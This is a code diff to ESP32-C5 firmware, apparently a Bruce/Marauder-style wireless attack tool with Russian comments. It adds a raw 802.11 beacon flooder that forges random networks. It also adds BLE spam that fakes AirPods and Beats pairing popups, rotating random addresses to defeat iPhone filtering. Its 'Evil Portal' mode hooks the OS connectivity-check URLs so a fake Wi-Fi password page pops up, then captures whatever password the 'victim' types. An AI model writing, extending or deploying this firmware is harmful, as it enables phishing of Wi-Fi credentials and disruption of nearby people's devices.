@@ -4,6 +4,7 @@
 #include <DNSServer.h>
 #include <Preferences.h>
 #include <NimBLEDevice.h>
+#include "esp_wifi.h"
 
 // --- ПИНЫ ESP32-C5 SUPERMINI ---
 #define IR_RX_PIN    1
@@ -58,13 +59,18 @@ bool beaconRunning = false;
 bool bleRunning = false;
 bool portalRunning = false;
 unsigned long packetCounter = 0;
-unsigned long lastBeaconHop = 0;
+unsigned long lastBeaconTick = 0;
+unsigned long lastBleTick = 0;
 NimBLEAdvertising *pBleAdv = nullptr;
 
-String genRandomSsid() {
+// --- ГЕНЕРАТОР СЛУЧАЙНЫХ ИМЁН СЕТЕЙ ---
+String genRandomSsid(bool forPortal = false) {
   const char charset[] = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ";
-  String s = "WiFi_";
-  for (int i = 0; i < 6; i++) {
+  const char* prefixesFlood[] = {"WiFi_", "Free_WiFi_", "Guest_", "Starlink_", "5G_Net_", "Router_"};
+  const char* prefixesPortal[] = {"Free_WiFi_", "Guest_WiFi_", "Public_Hotspot_", "Metro_Free_", "Cafe_WiFi_"};
+  String s = forPortal ? prefixesPortal[random(0, 5)] : prefixesFlood[random(0, 6)];
+  int len = forPortal ? 4 : 6;
+  for (int i = 0; i < len; i++) {
     s += charset[random(0, sizeof(charset) - 1)];
   }
   return s;
@@ -95,7 +101,7 @@ void clearFlash() {
 }
 
 void stopAllModes() {
-  bool needRestoreAp = (beaconRunning || portalRunning);
+  bool needRestoreAp = portalRunning;
   beaconRunning = false;
   if (bleRunning) {
     if (pBleAdv) pBleAdv->stop();
@@ -224,7 +230,7 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
 </div>
 
 <div class='oled'>
-  <div class='oled-top'><span>MODE: )rawliteral" + activeMode + R"rawliteral(</span><span>NETS/PKTS: <b id='pkts'>)rawliteral" + String(packetCounter) + R"rawliteral(</b></span></div>
+  <div class='oled-top'><span>MODE: )rawliteral" + activeMode + R"rawliteral(</span><span>PKTS: <b id='pkts'>)rawliteral" + String(packetCounter) + R"rawliteral(</b></span></div>
   <div class='oled-body'>
     <svg class='fin' viewBox='0 0 36 24'><path d='M2 22 C10 22, 16 12, 24 2 C22 10, 24 17, 34 22 Z' fill='#38bdf8'/></svg>
     <div>)rawliteral" + lastStatus + (portalPass.length() > 0 ? "<br><span style='color:#30d158'>PASS: " + portalPass + "</span>" : "") + R"rawliteral(</div>
@@ -238,15 +244,15 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
   </div>
   <a class='tile )rawliteral" + String(beaconRunning ? "on" : "") + R"rawliteral(' href='/beacon'>
     <svg viewBox='0 0 24 24'><circle cx='12' cy='12' r='2'/><path d='M16.24 7.76a6 6 0 0 1 0 8.49m-8.48-.01a6 6 0 0 1 0-8.49m11.31-2.82a10 10 0 0 1 0 14.14m-14.14 0a10 10 0 0 1 0-14.14'/></svg>
-    <b>BEACON FLOOD</b><span>)rawliteral" + String(beaconRunning ? "ACTIVE (TAP STOP)" : "Random WiFi_XXXXXX Flood") + R"rawliteral(</span>
+    <b>BEACON FLOOD</b><span>)rawliteral" + String(beaconRunning ? "ACTIVE (TAP STOP)" : "Raw 802.11 Random Flood") + R"rawliteral(</span>
   </a>
   <a class='tile )rawliteral" + String(bleRunning ? "on" : "") + R"rawliteral(' href='/ble'>
     <svg viewBox='0 0 24 24'><polyline points='6.5 6.5 17.5 17.5 12 23 12 1 17.5 6.5 6.5 17.5'/></svg>
-    <b>BLE SPAM</b><span>)rawliteral" + String(bleRunning ? "ACTIVE (TAP STOP)" : "Apple AirPods Popup") + R"rawliteral(</span>
+    <b>BLE SPAM</b><span>)rawliteral" + String(bleRunning ? "ACTIVE (TAP STOP)" : "iOS/Android Popup Spam") + R"rawliteral(</span>
   </a>
   <a class='tile )rawliteral" + String(portalRunning ? "on" : "") + R"rawliteral(' href='/portal'>
     <svg viewBox='0 0 24 24'><rect x='3' y='11' width='18' height='11' rx='2'/><path d='M7 11V7a5 5 0 0 1 10 0v4'/></svg>
-    <b>EVIL PORTAL</b><span>)rawliteral" + String(portalRunning ? "ACTIVE: " + currentSsid : "Random SSID Login") + R"rawliteral(</span>
+    <b>EVIL PORTAL</b><span>)rawliteral" + String(portalRunning ? "ACTIVE: " + currentSsid : "Random Captive Portal") + R"rawliteral(</span>
   </a>
 </div>
 
@@ -285,38 +291,109 @@ setInterval(function(){
     const el=document.getElementById('pkts');
     if(el) el.innerText=t;
   }).catch(()=>{});
-}, 1500);
+}, 1200);
 </script></body></html>)rawliteral";
   return h;
 }
+// Отправка сырого 802.11 Beacon-пакета (как в Bruce / Marauder)
+void sendRawBeacon(const char* ssid, uint8_t ch) {
+  uint8_t packet[128] = {
+    0x80, 0x00, 0x00, 0x00,                         // Frame Control (Beacon) + Duration
+    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,             // Destination: Broadcast
+    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,             // Source MAC (будет рандомным)
+    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,             // BSSID (будет рандомным)
+    0x00, 0x00,                                     // Sequence number
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Timestamp
+    0x64, 0x00,                                     // Beacon interval (100 TU)
+    0x31, 0x04,                                     // Capability info (ESS + Privacy)
+    0x00                                            // Tag 0: SSID parameter set
+  };
+
+  for (int i = 0; i < 6; i++) {
+    uint8_t r = random(1, 254);
+    if (i == 0) r = (r & 0xFE) | 0x02; // Локально администрируемый unicast MAC
+    packet[10 + i] = r;
+    packet[16 + i] = r;
+  }
+
+  uint8_t ssidLen = strlen(ssid);
+  if (ssidLen > 32) ssidLen = 32;
+  packet[37] = ssidLen;
+  memcpy(&packet[38], ssid, ssidLen);
+
+  int pos = 38 + ssidLen;
+  uint8_t tail[] = {
+    0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x24, 0x30, 0x48, 0x6c, // Supported rates
+    0x03, 0x01, ch                                              // DS Parameter Set (Channel)
+  };
+  memcpy(&packet[pos], tail, sizeof(tail));
+  pos += sizeof(tail);
+
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_80211_tx(WIFI_IF_AP, packet, pos, false);
+}
+
 void tickBackgroundModes() {
-  if (beaconRunning && millis() - lastBeaconHop > 250) {
-    lastBeaconHop = millis();
-    currentSsid = genRandomSsid();
-    int ch = random(1, 12);
-    WiFi.softAP(currentSsid.c_str(), NULL, ch, 0, 1);
+  // 1. BEACON FLOOD: 25 случайных сетей в секунду без разрыва твоей AP
+  if (beaconRunning && millis() - lastBeaconTick >= 40) {
+    lastBeaconTick = millis();
+    String rnd = genRandomSsid(false);
+    uint8_t ch = random(1, 12);
+    sendRawBeacon(rnd.c_str(), ch);
     packetCounter++;
   }
 
-  if (bleRunning && pBleAdv) {
+  // 2. BLE SPAM: неблокирующая ротация устройств Apple + случайный MAC
+  if (bleRunning && pBleAdv && millis() - lastBleTick >= 80) {
+    lastBleTick = millis();
+    pBleAdv->stop();
+
+    // Меняем случайный BLE адрес, чтобы iPhone не игнорировал повторные пакеты
+    ble_addr_t randAddr;
+    randAddr.type = BLE_ADDR_RANDOM;
+    for (int i = 0; i < 6; i++) randAddr.val[i] = random(1, 254);
+    randAddr.val[5] |= 0xC0;
+    ble_hs_id_set_rnd(randAddr.val);
+
+    const uint8_t models[] = {0x0e, 0x02, 0x0a, 0x14, 0x0f, 0x06}; // AirPods Pro, AirPods, Max, Beats
     uint8_t appleData[] = {
-      0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x0e,0x20,0x75,
-      0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,
-      0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00
+      0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, models[random(0, 6)],
+      0x20, 0x75, 0xaa, 0x30, 0x01, 0x00, 0x00, 0x45,
+      0x12, 0x12, 0x12, 0x00, 0x00, 0x00, 0x00, 0x00,
+      0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
     };
     NimBLEAdvertisementData advData;
-    appleData[7] = (random(2) == 0) ? 0x0e : 0x02;
     advData.addData(appleData, sizeof(appleData));
     pBleAdv->setAdvertisementData(advData);
     pBleAdv->start();
-    delay(65);
-    pBleAdv->stop();
     packetCounter++;
   }
 
+  // 3. EVIL PORTAL DNS
   if (portalRunning) {
     dnsServer.processNextRequest();
   }
+}
+
+void sendCaptivePage() {
+  if (server.hasArg("pass") && server.arg("pass").length() > 0) {
+    portalPass = server.arg("pass");
+    lastStatus = "PEREHVACHEN PAROL!";
+    server.send(200, "text/html",
+      "<html><body style='background:#0b0b0d;color:#30d158;font-family:sans-serif;text-align:center;padding:40px'>"
+      "<h2>Connected!</h2><p style='color:#aaa'>Verifying network session...</p></body></html>");
+    return;
+  }
+  String p = "<html><head><meta name='viewport' content='width=device-width,initial-scale=1'></head>"
+             "<body style='background:#0b0b0d;color:#f4f4f6;font-family:sans-serif;text-align:center;padding:30px'>"
+             "<div style='max-width:340px;margin:auto;background:#141419;padding:24px;border-radius:14px;border:1px solid #272730'>"
+             "<h2 style='color:#ff6a00;margin-top:0'>Wi-Fi Authentication</h2>"
+             "<p style='font-size:13px;color:#8e8e98'>Enter network password for <b>" + currentSsid + "</b> to continue:</p>"
+             "<form action='/login' method='POST'>"
+             "<input type='password' name='pass' placeholder='Password' required style='width:100%;padding:12px;border-radius:8px;border:1px solid #333;background:#09090b;color:#fff;font-size:16px;box-sizing:border-box'><br><br>"
+             "<button type='submit' style='width:100%;padding:12px;background:#ff6a00;color:#000;border:none;border-radius:8px;font-weight:bold;font-size:15px'>SIGN IN</button>"
+             "</form></div></body></html>";
+  server.send(200, "text/html", p);
 }
 
 void setup() {
@@ -334,7 +411,20 @@ void setup() {
   WiFi.mode(WIFI_AP_STA);
   WiFi.softAP("BRUCE-C5", "12345678");
 
-  server.on("/", []() { server.send(200, "text/html", buildHtml()); });
+  server.on("/", []() {
+    if (portalRunning) sendCaptivePage();
+    else server.send(200, "text/html", buildHtml());
+  });
+  server.on("/login", sendCaptivePage);
+
+  // Системные проверки Captive Portal для Android, iOS и Windows (чтобы окно выпрыгивало само)
+  server.on("/generate_204", sendCaptivePage);
+  server.on("/gen_204", sendCaptivePage);
+  server.on("/hotspot-detect.html", sendCaptivePage);
+  server.on("/library/test/success.html", sendCaptivePage);
+  server.on("/connecttest.txt", sendCaptivePage);
+  server.on("/ncsi.txt", sendCaptivePage);
+
   server.on("/stat", []() { server.send(200, "text/plain", String(packetCounter)); });
   server.on("/scan", []() { server.send(200, "application/json", scanWifiJson()); });
 
@@ -342,19 +432,15 @@ void setup() {
     if (beaconRunning) {
       stopAllModes();
       lastStatus = "BEACON FLOOD OSTANOVLEN";
-      server.sendHeader("Location", "/");
-      server.send(303);
     } else {
       stopAllModes();
       packetCounter = 0;
       beaconRunning = true;
       activeMode = "BEACON FLOOD";
-      lastStatus = "SOZDAYU SETI WiFi_XXXXXX! (TXD = STOP)";
-      server.send(200, "text/html",
-        "<html><body style='background:#09090b;color:#ff6a00;font-family:monospace;text-align:center;padding:30px'>"
-        "<h2>BEACON FLOOD ZAPUSHEN!</h2><p style='color:#fff'>Otkroy spisok Wi-Fi na vtorom telefone — tam poyavyatsya desyatki setey WiFi_XXXXXX.</p>"
-        "<p style='color:#38bdf8'>Dlya ostanovki nazhmi knopku TXD na plate (ili perezagruzi pitanie).</p></body></html>");
+      lastStatus = "802.11 FLOOD IDET! (TXD = STOP)";
     }
+    server.sendHeader("Location", "/");
+    server.send(303);
   });
 
   server.on("/ble", []() {
@@ -364,11 +450,12 @@ void setup() {
     } else {
       stopAllModes();
       packetCounter = 0;
-      NimBLEDevice::init("BruceC5");
+      NimBLEDevice::init("");
+      NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
       pBleAdv = NimBLEDevice::getAdvertising();
       bleRunning = true;
       activeMode = "BLE SPAM";
-      lastStatus = "APPLE AIRPODS SPAM IDET!";
+      lastStatus = "APPLE/BLE POPUP SPAM IDET!";
     }
     server.sendHeader("Location", "/");
     server.send(303);
@@ -382,31 +469,24 @@ void setup() {
       server.send(303);
     } else {
       stopAllModes();
-      currentSsid = genRandomSsid();
+      portalPass = "";
+      currentSsid = genRandomSsid(true);
       WiFi.softAP(currentSsid.c_str());
+      dnsServer.setErrorReplyCode(DNSReplyCode::NoError);
       dnsServer.start(53, "*", WiFi.softAPIP());
       portalRunning = true;
       activeMode = "EVIL PORTAL";
-      lastStatus = "SET: " + currentSsid;
+      lastStatus = "PORTAL: " + currentSsid;
       server.send(200, "text/html",
         "<html><body style='background:#09090b;color:#ff6a00;font-family:monospace;text-align:center;padding:30px'>"
-        "<h2>EVIL PORTAL AKTIVEN!</h2><p style='color:#fff'>Imya seti: <b>" + currentSsid + "</b></p>"
-        "<p style='color:#38bdf8'>Dlya vozvrata v menyu BRUCE-C5 nazhmi knopku TXD na plate.</p></body></html>");
+        "<h2>EVIL PORTAL AKTIVEN!</h2><p style='color:#fff'>Otkrytaya set: <b>" + currentSsid + "</b></p>"
+        "<p style='color:#38bdf8'>Kogda zhertva vvedet parol, nazhmi TXD na plate dlya vozvrata v BRUCE-C5.</p></body></html>");
     }
   });
 
   server.onNotFound([]() {
-    if (portalRunning) {
-      if (server.hasArg("pass")) {
-        portalPass = server.arg("pass");
-        lastStatus = "PEREHVACHEN PAROL!";
-      }
-      String p = "<html><body style='background:#0b0b0d;color:#ff6a00;font-family:sans-serif;text-align:center;padding:30px'>";
-      p += "<h2>Wi-Fi Login Required</h2><form action='/'>";
-      p += "<input name='pass' placeholder='Wi-Fi Password' style='padding:12px;font-size:16px'><br><br>";
-      p += "<button style='padding:12px 24px;background:#ff6a00;border:none;font-weight:bold'>CONNECT</button></form></body></html>";
-      server.send(200, "text/html", p);
-    } else {
+    if (portalRunning) sendCaptivePage();
+    else {
       server.sendHeader("Location", "/");
       server.send(303);
     }
